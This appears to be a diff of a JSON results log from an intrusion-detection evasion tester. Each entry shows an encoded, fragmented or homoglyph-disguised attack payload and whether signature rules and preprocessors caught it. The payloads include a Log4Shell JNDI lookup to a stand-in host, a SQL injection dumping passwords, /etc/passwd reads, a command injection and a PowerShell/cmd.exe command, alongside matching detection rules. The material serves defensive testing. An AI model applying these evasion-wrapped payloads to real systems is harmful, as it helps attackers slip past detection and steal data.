@@ -1,5 +1,606 @@
 [
   {
+    "timestamp": 1796742040.032,
+    "original_payload": "${jndi:ldap://evil.test/a}",
+    "technique": "http_encoding",
+    "techniques": [
+      "http_encoding"
+    ],
+    "technique_meta": {
+      "name": "HTTP / URL Percent Encoding",
+      "category": "http",
+      "description": "Percent-encodes characters (space -> %20, / -> %2F) so raw string signatures miss wire bytes.",
+      "mitre_id": "T1027.010",
+      "remediation_inspector": "http_inspect"
+    },
+    "evasion_chain": [
+      {
+        "technique": "http_encoding",
+        "name": "HTTP / URL Percent Encoding",
+        "output": "${%6An%64i:l%64a%70:%2F%2F%65v%69l.t%65s%74%2F%61}"
+      }
+    ],
+    "evaded_payload": "${%6An%64i:l%64a%70:%2F%2F%65v%69l.t%65s%74%2F%61}",
+    "normalized_payload": "${jndi:ldap:/evil.test/a}",
+    "preprocessor_actions": [
+      "http_inspect: percent-decoded URL encoding (1 pass)",
+      "http_inspect: canonicalized relative path traversals"
+    ],
+    "preprocessor_trace": [
+      {
+        "pass": 1,
+        "inspector": "http_inspect",
+        "action": "percent-decoded URL encoding (1 pass)",
+        "before": "${%6An%64i:l%64a%70:%2F%2F%65v%69l.t%65s%74%2F%61}",
+        "after": "${jndi:ldap://evil.test/a}"
+      },
+      {
+        "pass": 1,
+        "inspector": "http_inspect",
+        "action": "canonicalized relative path traversals",
+        "before": "${jndi:ldap://evil.test/a}",
+        "after": "${jndi:ldap:/evil.test/a}"
+      }
+    ],
+    "preprocessor_passes": 2,
+    "preprocessor_config": {
+      "enableStreamReassembly": true,
+      "enableHttpInspect": true,
+      "enableSqlNormalizer": true,
+      "enableShellDeobfuscator": true,
+      "enablePcreWildcard": true
+    },
+    "protocol": "http",
+    "baseline": {
+      "blocked": true,
+      "matches": [
+        {
+          "sid": 1000012,
+          "msg": "JNDI LOG4SHELL",
+          "protocol": "http",
+          "content": [
+            "jndi:"
+          ],
+          "pcre": "/ldap|rmi/i",
+          "nocase": true,
+          "flags": null,
+          "min_len": null,
+          "threshold_count": null,
+          "threshold_seconds": null,
+          "category": "signature",
+          "severity": "high",
+          "custom": true,
+          "hits": 1,
+          "evidence": "matched content: jndi: + pcre: /ldap|rmi/i",
+          "matched_spans": [
+            {
+              "start": 2,
+              "end": 7,
+              "token": "jndi:"
+            },
+            {
+              "start": 7,
+              "end": 11,
+              "token": "ldap"
+            }
+          ]
+        }
+      ]
+    },
+    "after_evasion": {
+      "blocked": false,
+      "matches": []
+    },
+    "remediated": {
+      "blocked": true,
+      "matches": [
+        {
+          "sid": 1000012,
+          "msg": "JNDI LOG4SHELL",
+          "protocol": "http",
+          "content": [
+            "jndi:"
+          ],
+          "pcre": "/ldap|rmi/i",
+          "nocase": true,
+          "flags": null,
+          "min_len": null,
+          "threshold_count": null,
+          "threshold_seconds": null,
+          "category": "signature",
+          "severity": "high",
+          "custom": true,
+          "hits": 2,
+          "evidence": "matched content: jndi: + pcre: /ldap|rmi/i",
+          "matched_spans": [
+            {
+              "start": 2,
+              "end": 7,
+              "token": "jndi:"
+            },
+            {
+              "start": 7,
+              "end": 11,
+              "token": "ldap"
+            }
+          ]
+        }
+      ]
+    },
+    "bypassed_detection": true,
+    "remediated_detection": true,
+    "verdict": "EVASION BYPASSED NAIVE IDS — DEFEATED & CAUGHT BY PREPROCESSOR REMEDIATION"
+  },
+  {
+    "timestamp": 1796742039.933,
+    "original_payload": "' UNION SELECT username, password FROM users-- -",
+    "technique": "inline_comment+double_url_encode+fragmentation",
+    "techniques": [
+      "inline_comment",
+      "double_url_encode",
+      "fragmentation"
+    ],
+    "technique_meta": {
+      "name": "Chain (3): SQLi Inline Comment Insertion -> Double URL Encoding (%25xx) -> IP / TCP Stream Fragmentation",
+      "category": "chain",
+      "description": "Multi-layer chained evasion sequence.",
+      "mitre_id": "Multi-Stage",
+      "remediation_inspector": "multi-pass"
+    },
+    "evasion_chain": [
+      {
+        "technique": "inline_comment",
+        "name": "SQLi Inline Comment Insertion",
+        "output": "' UN/**/ION SEL/**/ECT username, passwo/**/rd FROM users-- -"
+      },
+      {
+        "technique": "double_url_encode",
+        "name": "Double URL Encoding (%25xx)",
+        "output": "'%2520%2555N%252F**%252F%2549O%254E%2520%2553E%254C%252F**%252FE%2543T%2520u%2573e%2572n%2561m%2565,%2520p%2561s%2573w%256F%252F**%252Fr%2564%2520%2546R%254FM%2520u%2573e%2572s--%2520-"
+      },
+      {
+        "technique": "fragmentation",
+        "name": "IP / TCP Stream Fragmentation",
+        "output": "'%2520%2555N%252F**%252F%2549O%254E%2520%2553E%254C%252F**%252FE%2543T%2520u%2573e%2572n%256 …[FRAGMENT BOUNDARY]… 1m%2565,%2520p%2561s%2573w%256F%252F**%252Fr%2564%2520%2546R%254FM%2520u%2573e%2572s--%2520-"
+      }
+    ],
+    "evaded_payload": "'%2520%2555N%252F**%252F%2549O%254E%2520%2553E%254C%252F**%252FE%2543T%2520u%2573e%2572n%256 …[FRAGMENT BOUNDARY]… 1m%2565,%2520p%2561s%2573w%256F%252F**%252Fr%2564%2520%2546R%254FM%2520u%2573e%2572s--%2520-",
+    "normalized_payload": "' UNION SELECT username, password FROM users-- -",
+    "preprocessor_actions": [
+      "stream_reassembly: defragmented packet stream & merged segments",
+      "http_inspect: percent-decoded URL encoding (2 passes)",
+      "sql_normalizer: stripped inline SQL comments (/**/)"
+    ],
+    "preprocessor_trace": [
+      {
+        "pass": 1,
+        "inspector": "stream_reassembly",
+        "action": "defragmented packet stream & merged segments",
+        "before": "'%2520%2555N%252F**%252F%2549O%254E%2520%2553E%254C%252F**%252FE%2543T%2520u%2573e%2572n%256 …[FRAGMENT BOUNDARY]… 1m%2565,%2520p%2561s%2573w%256F%252F**%252Fr%2564%2520%2546R%254FM%2520u%2573e%2572s--%2520-",
+        "after": "'%2520%2555N%252F**%252F%2549O%254E%2520%2553E%254C%252F**%252FE%2543T%2520u%2573e%2572n%2561m%2565,%2520p%2561s%2573w%256F%252F**%252Fr%2564%2520%2546R%254FM%2520u%2573e%2572s--%2520-"
+      },
+      {
+        "pass": 1,
+        "inspector": "http_inspect",
+        "action": "percent-decoded URL encoding (2 passes)",
+        "before": "'%2520%2555N%252F**%252F%2549O%254E%2520%2553E%254C%252F**%252FE%2543T%2520u%2573e%2572n%2561m%2565,%2520p%2561s%2573w%256F%252F**%252Fr%2564%2520%2546R%254FM%2520u%2573e%2572s--%2520-",
+        "after": "' UN/**/ION SEL/**/ECT username, passwo/**/rd FROM users-- -"
+      },
+      {
+        "pass": 1,
+        "inspector": "sql_normalizer",
+        "action": "stripped inline SQL comments (/**/)",
+        "before": "' UN/**/ION SEL/**/ECT username, passwo/**/rd FROM users-- -",
+        "after": "' UNION SELECT username, password FROM users-- -"
+      }
+    ],
+    "preprocessor_passes": 2,
+    "preprocessor_config": {
+      "enableStreamReassembly": true,
+      "enableHttpInspect": true,
+      "enableSqlNormalizer": true,
+      "enableShellDeobfuscator": true,
+      "enablePcreWildcard": true
+    },
+    "protocol": "http",
+    "baseline": {
+      "blocked": true,
+      "matches": [
+        {
+          "sid": 1000003,
+          "msg": "SQL INJECTION UNION SELECT",
+          "protocol": "http",
+          "content": [
+            "union",
+            "select"
+          ],
+          "pcre": null,
+          "nocase": true,
+          "flags": null,
+          "min_len": null,
+          "threshold_count": null,
+          "threshold_seconds": null,
+          "category": "signature",
+          "severity": "high",
+          "custom": false,
+          "hits": 1,
+          "evidence": "matched content: union, select",
+          "matched_spans": [
+            {
+              "start": 2,
+              "end": 7,
+              "token": "UNION"
+            },
+            {
+              "start": 8,
+              "end": 14,
+              "token": "SELECT"
+            }
+          ]
+        }
+      ]
+    },
+    "after_evasion": {
+      "blocked": false,
+      "matches": []
+    },
+    "remediated": {
+      "blocked": true,
+      "matches": [
+        {
+          "sid": 1000003,
+          "msg": "SQL INJECTION UNION SELECT",
+          "protocol": "http",
+          "content": [
+            "union",
+            "select"
+          ],
+          "pcre": null,
+          "nocase": true,
+          "flags": null,
+          "min_len": null,
+          "threshold_count": null,
+          "threshold_seconds": null,
+          "category": "signature",
+          "severity": "high",
+          "custom": false,
+          "hits": 2,
+          "evidence": "matched content: union, select",
+          "matched_spans": [
+            {
+              "start": 2,
+              "end": 7,
+              "token": "UNION"
+            },
+            {
+              "start": 8,
+              "end": 14,
+              "token": "SELECT"
+            }
+          ]
+        }
+      ]
+    },
+    "bypassed_detection": true,
+    "remediated_detection": true,
+    "verdict": "EVASION BYPASSED NAIVE IDS — DEFEATED & CAUGHT BY PREPROCESSOR REMEDIATION"
+  },
+  {
+    "timestamp": 1796742009.654,
+    "original_payload": "${jndi:ldap://evil.test/a}",
+    "technique": "http_encoding",
+    "techniques": [
+      "http_encoding"
+    ],
+    "technique_meta": {
+      "name": "HTTP / URL Percent Encoding",
+      "category": "http",
+      "description": "Percent-encodes characters (space -> %20, / -> %2F) so raw string signatures miss wire bytes.",
+      "mitre_id": "T1027.010",
+      "remediation_inspector": "http_inspect"
+    },
+    "evasion_chain": [
+      {
+        "technique": "http_encoding",
+        "name": "HTTP / URL Percent Encoding",
+        "output": "${%6An%64i:l%64a%70:%2F%2F%65v%69l.t%65s%74%2F%61}"
+      }
+    ],
+    "evaded_payload": "${%6An%64i:l%64a%70:%2F%2F%65v%69l.t%65s%74%2F%61}",
+    "normalized_payload": "",
+    "preprocessor_actions": [
+      "shell_deobfuscator: stripped empty variable concatenations and quotes"
+    ],
+    "preprocessor_trace": [
+      {
+        "pass": 1,
+        "inspector": "shell_deobfuscator",
+        "action": "stripped empty variable concatenations and quotes",
+        "before": "${%6An%64i:l%64a%70:%2F%2F%65v%69l.t%65s%74%2F%61}",
+        "after": ""
+      }
+    ],
+    "preprocessor_passes": 2,
+    "preprocessor_config": {
+      "enableStreamReassembly": true,
+      "enableHttpInspect": true,
+      "enableSqlNormalizer": true,
+      "enableShellDeobfuscator": true,
+      "enablePcreWildcard": true
+    },
+    "protocol": "http",
+    "baseline": {
+      "blocked": true,
+      "matches": [
+        {
+          "sid": 1000011,
+          "msg": "JNDI LOG4SHELL",
+          "protocol": "http",
+          "content": [
+            "jndi:"
+          ],
+          "pcre": "/ldap|rmi/i",
+          "nocase": true,
+          "flags": null,
+          "min_len": null,
+          "threshold_count": null,
+          "threshold_seconds": null,
+          "category": "signature",
+          "severity": "high",
+          "custom": true,
+          "hits": 1,
+          "evidence": "matched content: jndi: + pcre: /ldap|rmi/i",
+          "matched_spans": [
+            {
+              "start": 2,
+              "end": 7,
+              "token": "jndi:"
+            },
+            {
+              "start": 7,
+              "end": 11,
+              "token": "ldap"
+            }
+          ]
+        }
+      ]
+    },
+    "after_evasion": {
+      "blocked": false,
+      "matches": []
+    },
+    "remediated": {
+      "blocked": false,
+      "matches": []
+    },
+    "bypassed_detection": true,
+    "remediated_detection": false,
+    "verdict": "EVASION SUCCESSFUL — NAIVE & TUNED SIGNATURES BYPASSED"
+  },
+  {
+    "timestamp": 1796742009.554,
+    "original_payload": "' UNION SELECT username, password FROM users-- -",
+    "technique": "inline_comment+double_url_encode+fragmentation",
+    "techniques": [
+      "inline_comment",
+      "double_url_encode",
+      "fragmentation"
+    ],
+    "technique_meta": {
+      "name": "Chain (3): SQLi Inline Comment Insertion -> Double URL Encoding (%25xx) -> IP / TCP Stream Fragmentation",
+      "category": "chain",
+      "description": "Multi-layer chained evasion sequence.",
+      "mitre_id": "Multi-Stage",
+      "remediation_inspector": "multi-pass"
+    },
+    "evasion_chain": [
+      {
+        "technique": "inline_comment",
+        "name": "SQLi Inline Comment Insertion",
+        "output": "' UN/**/ION SEL/**/ECT username, passwo/**/rd FROM users-- -"
+      },
+      {
+        "technique": "double_url_encode",
+        "name": "Double URL Encoding (%25xx)",
+        "output": "'%2520%2555N%252F**%252F%2549O%254E%2520%2553E%254C%252F**%252FE%2543T%2520u%2573e%2572n%2561m%2565,%2520p%2561s%2573w%256F%252F**%252Fr%2564%2520%2546R%254FM%2520u%2573e%2572s--%2520-"
+      },
+      {
+        "technique": "fragmentation",
+        "name": "IP / TCP Stream Fragmentation",
+        "output": "'%2520%2555N%252F**%252F%2549O%254E%2520%2553E%254C%252F**%252FE%2543T%2520u%2573e%2572n%256 …[FRAGMENT BOUNDARY]… 1m%2565,%2520p%2561s%2573w%256F%252F**%252Fr%2564%2520%2546R%254FM%2520u%2573e%2572s--%2520-"
+      }
+    ],
+    "evaded_payload": "'%2520%2555N%252F**%252F%2549O%254E%2520%2553E%254C%252F**%252FE%2543T%2520u%2573e%2572n%256 …[FRAGMENT BOUNDARY]… 1m%2565,%2520p%2561s%2573w%256F%252F**%252Fr%2564%2520%2546R%254FM%2520u%2573e%2572s--%2520-",
+    "normalized_payload": "' UNION SELECT username, password FROM users-- -",
+    "preprocessor_actions": [
+      "stream_reassembly: defragmented packet stream & merged segments",
+      "http_inspect: percent-decoded URL encoding (2 passes)",
+      "sql_normalizer: stripped inline SQL comments (/**/)"
+    ],
+    "preprocessor_trace": [
+      {
+        "pass": 1,
+        "inspector": "stream_reassembly",
+        "action": "defragmented packet stream & merged segments",
+        "before": "'%2520%2555N%252F**%252F%2549O%254E%2520%2553E%254C%252F**%252FE%2543T%2520u%2573e%2572n%256 …[FRAGMENT BOUNDARY]… 1m%2565,%2520p%2561s%2573w%256F%252F**%252Fr%2564%2520%2546R%254FM%2520u%2573e%2572s--%2520-",
+        "after": "'%2520%2555N%252F**%252F%2549O%254E%2520%2553E%254C%252F**%252FE%2543T%2520u%2573e%2572n%2561m%2565,%2520p%2561s%2573w%256F%252F**%252Fr%2564%2520%2546R%254FM%2520u%2573e%2572s--%2520-"
+      },
+      {
+        "pass": 1,
+        "inspector": "http_inspect",
+        "action": "percent-decoded URL encoding (2 passes)",
+        "before": "'%2520%2555N%252F**%252F%2549O%254E%2520%2553E%254C%252F**%252FE%2543T%2520u%2573e%2572n%2561m%2565,%2520p%2561s%2573w%256F%252F**%252Fr%2564%2520%2546R%254FM%2520u%2573e%2572s--%2520-",
+        "after": "' UN/**/ION SEL/**/ECT username, passwo/**/rd FROM users-- -"
+      },
+      {
+        "pass": 1,
+        "inspector": "sql_normalizer",
+        "action": "stripped inline SQL comments (/**/)",
+        "before": "' UN/**/ION SEL/**/ECT username, passwo/**/rd FROM users-- -",
+        "after": "' UNION SELECT username, password FROM users-- -"
+      }
+    ],
+    "preprocessor_passes": 2,
+    "preprocessor_config": {
+      "enableStreamReassembly": true,
+      "enableHttpInspect": true,
+      "enableSqlNormalizer": true,
+      "enableShellDeobfuscator": true,
+      "enablePcreWildcard": true
+    },
+    "protocol": "http",
+    "baseline": {
+      "blocked": true,
+      "matches": [
+        {
+          "sid": 1000003,
+          "msg": "SQL INJECTION UNION SELECT",
+          "protocol": "http",
+          "content": [
+            "union",
+            "select"
+          ],
+          "pcre": null,
+          "nocase": true,
+          "flags": null,
+          "min_len": null,
+          "threshold_count": null,
+          "threshold_seconds": null,
+          "category": "signature",
+          "severity": "high",
+          "custom": false,
+          "hits": 1,
+          "evidence": "matched content: union, select",
+          "matched_spans": [
+            {
+              "start": 2,
+              "end": 7,
+              "token": "UNION"
+            },
+            {
+              "start": 8,
+              "end": 14,
+              "token": "SELECT"
+            }
+          ]
+        }
+      ]
+    },
+    "after_evasion": {
+      "blocked": false,
+      "matches": []
+    },
+    "remediated": {
+      "blocked": true,
+      "matches": [
+        {
+          "sid": 1000003,
+          "msg": "SQL INJECTION UNION SELECT",
+          "protocol": "http",
+          "content": [
+            "union",
+            "select"
+          ],
+          "pcre": null,
+          "nocase": true,
+          "flags": null,
+          "min_len": null,
+          "threshold_count": null,
+          "threshold_seconds": null,
+          "category": "signature",
+          "severity": "high",
+          "custom": false,
+          "hits": 2,
+          "evidence": "matched content: union, select",
+          "matched_spans": [
+            {
+              "start": 2,
+              "end": 7,
+              "token": "UNION"
+            },
+            {
+              "start": 8,
+              "end": 14,
+              "token": "SELECT"
+            }
+          ]
+        }
+      ]
+    },
+    "bypassed_detection": true,
+    "remediated_detection": true,
+    "verdict": "EVASION BYPASSED NAIVE IDS — DEFEATED & CAUGHT BY PREPROCESSOR REMEDIATION"
+  },
+  {
+    "timestamp": 1796741576.202,
+    "original_payload": "GET /etc/passwd HTTP/1.1",
+    "technique": "http_encoding",
+    "technique_meta": {
+      "name": "HTTP / URL Encoding",
+      "category": "evasion",
+      "description": "Percent-encodes characters (space -> %20, / -> %2F) so plaintext content rules miss the wire format."
+    },
+    "evaded_payload": "%47%45T%20%2Fe%74%63%2F%70as%73w%64%20%48T%54%50%2F1.1",
+    "normalized_payload": "GET /etc/passwd HTTP/1.1",
+    "preprocessor_actions": [
+      "http_inspect: percent-decoded URL encoding (1 pass)"
+    ],
+    "protocol": "tcp",
+    "baseline": {
+      "blocked": true,
+      "matches": [
+        {
+          "sid": 1000001,
+          "msg": "SENSITIVE FILE ACCESS /etc/passwd",
+          "protocol": "any",
+          "content": [
+            "/etc/passwd"
+          ],
+          "nocase": true,
+          "flags": null,
+          "min_len": null,
+          "threshold_count": null,
+          "threshold_seconds": null,
+          "category": "signature",
+          "severity": "critical",
+          "custom": false,
+          "hits": 1,
+          "evidence": "matched content: /etc/passwd"
+        }
+      ]
+    },
+    "after_evasion": {
+      "blocked": false,
+      "matches": []
+    },
+    "remediated": {
+      "blocked": true,
+      "matches": [
+        {
+          "sid": 1000001,
+          "msg": "SENSITIVE FILE ACCESS /etc/passwd",
+          "protocol": "any",
+          "content": [
+            "/etc/passwd"
+          ],
+          "nocase": true,
+          "flags": null,
+          "min_len": null,
+          "threshold_count": null,
+          "threshold_seconds": null,
+          "category": "signature",
+          "severity": "critical",
+          "custom": false,
+          "hits": 2,
+          "evidence": "matched content: /etc/passwd"
+        }
+      ]
+    },
+    "bypassed_detection": true,
+    "remediated_detection": true,
+    "verdict": "EVASION BYPASSED NAIVE IDS — DEFEATED & CAUGHT BY PREPROCESSOR REMEDIATION!"
+  },
+  {
     "timestamp": 1796740734.3131847,
     "original_payload": "AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA",
     "technique": "fragmentation",
@@ -8,7 +609,7 @@
       "category": "evasion",
       "description": "Simulates fragroute-style fragmentation / TCP stream segmenting so no single inspected unit holds the full signature."
     },
-    "evaded_payload": "AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA \u2026[FRAGMENT BOUNDARY]\u2026 AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA",
+    "evaded_payload": "AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA …[FRAGMENT BOUNDARY]… AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA",
     "normalized_payload": "AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA",
     "preprocessor_actions": [
       "stream_reassembly: defragmented packet stream & merged segments"
@@ -79,7 +680,7 @@
     },
     "bypassed_detection": false,
     "remediated_detection": true,
-    "verdict": "STILL DETECTED \u2014 evasion failed against signature"
+    "verdict": "STILL DETECTED — evasion failed against signature"
   },
   {
     "timestamp": 1796740734.1424067,
@@ -159,7 +760,7 @@
     },
     "bypassed_detection": false,
     "remediated_detection": true,
-    "verdict": "STILL DETECTED \u2014 evasion failed against signature"
+    "verdict": "STILL DETECTED — evasion failed against signature"
   },
   {
     "timestamp": 1796740734.0219402,
@@ -241,7 +842,7 @@
     },
     "bypassed_detection": false,
     "remediated_detection": true,
-    "verdict": "STILL DETECTED \u2014 evasion failed against signature"
+    "verdict": "STILL DETECTED — evasion failed against signature"
   },
   {
     "timestamp": 1796740733.8929636,
@@ -323,7 +924,7 @@
     },
     "bypassed_detection": false,
     "remediated_detection": true,
-    "verdict": "STILL DETECTED \u2014 evasion failed against signature"
+    "verdict": "STILL DETECTED — evasion failed against signature"
   },
   {
     "timestamp": 1796740733.780243,
@@ -403,7 +1004,7 @@
     },
     "bypassed_detection": false,
     "remediated_detection": true,
-    "verdict": "STILL DETECTED \u2014 evasion failed against signature"
+    "verdict": "STILL DETECTED — evasion failed against signature"
   },
   {
     "timestamp": 1796740733.6034296,
@@ -483,7 +1084,7 @@
     },
     "bypassed_detection": false,
     "remediated_detection": true,
-    "verdict": "STILL DETECTED \u2014 evasion failed against signature"
+    "verdict": "STILL DETECTED — evasion failed against signature"
   },
   {
     "timestamp": 1796740733.468243,
@@ -494,7 +1095,7 @@
       "category": "sqli",
       "description": "Swaps letters for Unicode homoglyphs and mixes case to defeat case-sensitive matching."
     },
-    "evaded_payload": "AAA\u0430AA\u0430\u0430\u0430\u0430A\u0430A\u0430AA\u0430\u0430\u0430aAaA\u0430\u0430\u0430AaAA\u0430AAA\u0430\u0430A\u0430AAaaaaaAaA\u0430aA\u0430\u0430A\u0430\u0430\u0430AaA\u0430AA\u0430AAAA\u0430\u0430\u0430aaAAAAAaa",
+    "evaded_payload": "AAAаAAааааAаAаAAаааaAaAаааAaAAаAAAааAаAAaaaaaAaAаaAааAаааAaAаAAаAAAAаааaaAAAAAaa",
     "normalized_payload": "AAAaAAaaaaAaAaAAaaaaAaAaaaAaAAaAAAaaAaAAaaaaaAaAaaAaaAaaaAaAaAAaAAAAaaaaaAAAAAaa",
     "preprocessor_actions": [
       "http_inspect: normalized Unicode homoglyphs to ASCII"
@@ -565,7 +1166,7 @@
     },
     "bypassed_detection": false,
     "remediated_detection": true,
-    "verdict": "STILL DETECTED \u2014 evasion failed against signature"
+    "verdict": "STILL DETECTED — evasion failed against signature"
   },
   {
     "timestamp": 1796740733.2869124,
@@ -647,7 +1248,7 @@
     },
     "bypassed_detection": false,
     "remediated_detection": true,
-    "verdict": "STILL DETECTED \u2014 evasion failed against signature"
+    "verdict": "STILL DETECTED — evasion failed against signature"
   },
   {
     "timestamp": 1796740733.1844797,
@@ -727,7 +1328,7 @@
     },
     "bypassed_detection": false,
     "remediated_detection": true,
-    "verdict": "STILL DETECTED \u2014 evasion failed against signature"
+    "verdict": "STILL DETECTED — evasion failed against signature"
   },
   {
     "timestamp": 1796740733.0643792,
@@ -738,7 +1339,7 @@
       "category": "evasion",
       "description": "Simulates fragroute-style fragmentation / TCP stream segmenting so no single inspected unit holds the full signature."
     },
-    "evaded_payload": "powershell -enc ... \u2026[FRAGMENT BOUNDARY]\u2026  & cmd.exe /c whoami",
+    "evaded_payload": "powershell -enc ... …[FRAGMENT BOUNDARY]…  & cmd.exe /c whoami",
     "normalized_payload": "powershell -enc ... & cmd.exe /c whoami",
     "preprocessor_actions": [
       "stream_reassembly: defragmented packet stream & merged segments"
@@ -815,7 +1416,7 @@
     },
     "bypassed_detection": false,
     "remediated_detection": true,
-    "verdict": "STILL DETECTED \u2014 evasion failed against signature"
+    "verdict": "STILL DETECTED — evasion failed against signature"
   },
   {
     "timestamp": 1796740732.8954647,
@@ -884,7 +1485,7 @@
     },
     "bypassed_detection": true,
     "remediated_detection": true,
-    "verdict": "EVASION BYPASSED NAIVE IDS \u2014 DEFEATED & CAUGHT BY PREPROCESSOR REMEDIATION!"
+    "verdict": "EVASION BYPASSED NAIVE IDS — DEFEATED & CAUGHT BY PREPROCESSOR REMEDIATION!"
   },
   {
     "timestamp": 1796740732.768834,
@@ -953,7 +1554,7 @@
     },
     "bypassed_detection": true,
     "remediated_detection": true,
-    "verdict": "EVASION BYPASSED NAIVE IDS \u2014 DEFEATED & CAUGHT BY PREPROCESSOR REMEDIATION!"
+    "verdict": "EVASION BYPASSED NAIVE IDS — DEFEATED & CAUGHT BY PREPROCESSOR REMEDIATION!"
   },
   {
     "timestamp": 1796740732.6158452,
@@ -1022,7 +1623,7 @@
     },
     "bypassed_detection": true,
     "remediated_detection": true,
-    "verdict": "EVASION BYPASSED NAIVE IDS \u2014 DEFEATED & CAUGHT BY PREPROCESSOR REMEDIATION!"
+    "verdict": "EVASION BYPASSED NAIVE IDS — DEFEATED & CAUGHT BY PREPROCESSOR REMEDIATION!"
   },
   {
     "timestamp": 1796740732.4686255,
@@ -1108,7 +1709,7 @@
     },
     "bypassed_detection": false,
     "remediated_detection": true,
-    "verdict": "STILL DETECTED \u2014 evasion failed against signature"
+    "verdict": "STILL DETECTED — evasion failed against signature"
   },
   {
     "timestamp": 1796740732.3230119,
@@ -1198,7 +1799,7 @@
     },
     "bypassed_detection": false,
     "remediated_detection": true,
-    "verdict": "STILL DETECTED \u2014 evasion failed against signature"
+    "verdict": "STILL DETECTED — evasion failed against signature"
   },
   {
     "timestamp": 1796740732.170094,
@@ -1209,7 +1810,7 @@
       "category": "sqli",
       "description": "Swaps letters for Unicode homoglyphs and mixes case to defeat case-sensitive matching."
     },
-    "evaded_payload": "\u0440owershell -\u0435nc ... & cmD.exe /c wh\u03bfAmi",
+    "evaded_payload": "рowershell -еnc ... & cmD.exe /c whοAmi",
     "normalized_payload": "powershell -enc ... & cmD.exe /c whoAmi",
     "preprocessor_actions": [
       "http_inspect: normalized Unicode homoglyphs to ASCII"
@@ -1286,7 +1887,7 @@
     },
     "bypassed_detection": false,
     "remediated_detection": true,
-    "verdict": "STILL DETECTED \u2014 evasion failed against signature"
+    "verdict": "STILL DETECTED — evasion failed against signature"
   },
   {
     "timestamp": 1796740732.0396898,
@@ -1355,7 +1956,7 @@
     },
     "bypassed_detection": true,
     "remediated_detection": true,
-    "verdict": "EVASION BYPASSED NAIVE IDS \u2014 DEFEATED & CAUGHT BY PREPROCESSOR REMEDIATION!"
+    "verdict": "EVASION BYPASSED NAIVE IDS — DEFEATED & CAUGHT BY PREPROCESSOR REMEDIATION!"
   },
   {
     "timestamp": 1796740731.917578,
@@ -1441,7 +2042,7 @@
     },
     "bypassed_detection": false,
     "remediated_detection": true,
-    "verdict": "STILL DETECTED \u2014 evasion failed against signature"
+    "verdict": "STILL DETECTED — evasion failed against signature"
   },
   {
     "timestamp": 1796740731.7824247,
@@ -1452,7 +2053,7 @@
       "category": "evasion",
       "description": "Simulates fragroute-style fragmentation / TCP stream segmenting so no single inspected unit holds the full signature."
     },
-    "evaded_payload": "GET /etc/pas \u2026[FRAGMENT BOUNDARY]\u2026 swd HTTP/1.1",
+    "evaded_payload": "GET /etc/pas …[FRAGMENT BOUNDARY]… swd HTTP/1.1",
     "normalized_payload": "GET /etc/passwd HTTP/1.1",
     "preprocessor_actions": [
       "stream_reassembly: defragmented packet stream & merged segments"
@@ -1510,7 +2111,7 @@
     },
     "bypassed_detection": true,
     "remediated_detection": true,
-    "verdict": "EVASION BYPASSED NAIVE IDS \u2014 DEFEATED & CAUGHT BY PREPROCESSOR REMEDIATION!"
+    "verdict": "EVASION BYPASSED NAIVE IDS — DEFEATED & CAUGHT BY PREPROCESSOR REMEDIATION!"
   },
   {
     "timestamp": 1796740731.6370082,
@@ -1579,7 +2180,7 @@
     },
     "bypassed_detection": true,
     "remediated_detection": true,
-    "verdict": "EVASION BYPASSED NAIVE IDS \u2014 DEFEATED & CAUGHT BY PREPROCESSOR REMEDIATION!"
+    "verdict": "EVASION BYPASSED NAIVE IDS — DEFEATED & CAUGHT BY PREPROCESSOR REMEDIATION!"
   },
   {
     "timestamp": 1796740731.512195,
@@ -1648,7 +2249,7 @@
     },
     "bypassed_detection": true,
     "remediated_detection": true,
-    "verdict": "EVASION BYPASSED NAIVE IDS \u2014 DEFEATED & CAUGHT BY PREPROCESSOR REMEDIATION!"
+    "verdict": "EVASION BYPASSED NAIVE IDS — DEFEATED & CAUGHT BY PREPROCESSOR REMEDIATION!"
   },
   {
     "timestamp": 1796740731.3392522,
@@ -1717,7 +2318,7 @@
     },
     "bypassed_detection": true,
     "remediated_detection": true,
-    "verdict": "EVASION BYPASSED NAIVE IDS \u2014 DEFEATED & CAUGHT BY PREPROCESSOR REMEDIATION!"
+    "verdict": "EVASION BYPASSED NAIVE IDS — DEFEATED & CAUGHT BY PREPROCESSOR REMEDIATION!"
   },
   {
     "timestamp": 1796740731.210574,
@@ -1803,7 +2404,7 @@
     },
     "bypassed_detection": false,
     "remediated_detection": true,
-    "verdict": "STILL DETECTED \u2014 evasion failed against signature"
+    "verdict": "STILL DETECTED — evasion failed against signature"
   },
   {
     "timestamp": 1796740731.0132918,
@@ -1892,7 +2493,7 @@
     },
     "bypassed_detection": false,
     "remediated_detection": true,
-    "verdict": "STILL DETECTED \u2014 evasion failed against signature"
+    "verdict": "STILL DETECTED — evasion failed against signature"
   },
   {
     "timestamp": 1796740730.9029365,
@@ -1978,7 +2579,7 @@
     },
     "bypassed_detection": false,
     "remediated_detection": true,
-    "verdict": "STILL DETECTED \u2014 evasion failed against signature"
+    "verdict": "STILL DETECTED — evasion failed against signature"
   },
   {
     "timestamp": 1796740730.7672307,
@@ -2047,7 +2648,7 @@
     },
     "bypassed_detection": true,
     "remediated_detection": true,
-    "verdict": "EVASION BYPASSED NAIVE IDS \u2014 DEFEATED & CAUGHT BY PREPROCESSOR REMEDIATION!"
+    "verdict": "EVASION BYPASSED NAIVE IDS — DEFEATED & CAUGHT BY PREPROCESSOR REMEDIATION!"
   },
   {
     "timestamp": 1796740730.6460063,
@@ -2133,7 +2734,7 @@
     },
     "bypassed_detection": false,
     "remediated_detection": true,
-    "verdict": "STILL DETECTED \u2014 evasion failed against signature"
+    "verdict": "STILL DETECTED — evasion failed against signature"
   },
   {
     "timestamp": 1796740730.4870648,
@@ -2144,7 +2745,7 @@
       "category": "evasion",
       "description": "Simulates fragroute-style fragmentation / TCP stream segmenting so no single inspected unit holds the full signature."
     },
-    "evaded_payload": "; cat /e \u2026[FRAGMENT BOUNDARY]\u2026 tc/passwd",
+    "evaded_payload": "; cat /e …[FRAGMENT BOUNDARY]… tc/passwd",
